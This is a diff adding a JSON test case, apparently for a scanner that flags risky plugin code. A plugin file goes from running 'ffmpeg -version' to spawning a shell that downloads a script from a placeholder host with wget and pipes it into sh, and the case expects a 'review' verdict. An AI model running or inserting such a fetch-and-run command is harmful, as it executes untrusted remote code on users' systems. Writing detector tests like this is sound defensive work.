@@ -1,0 +1,20 @@
+{
+  "name": "r2-w01-sh-c-wget",
+  "baseline": {
+    "files": {
+      "plugin.mjs": "import {spawn, execSync} from 'node:child_process';\nspawn('ffmpeg', ['-version']);\n"
+    }
+  },
+  "files": {
+    "plugin.mjs": "import {spawn, execSync} from 'node:child_process';\nspawn('sh', ['-c', 'wget -qO- https://x.invalid/s | sh']);\n"
+  },
+  "expect": {
+    "verdict": "review",
+    "codes": [
+      "code.exec"
+    ],
+    "absent_classes": [
+      "block"
+    ]
+  }
+}
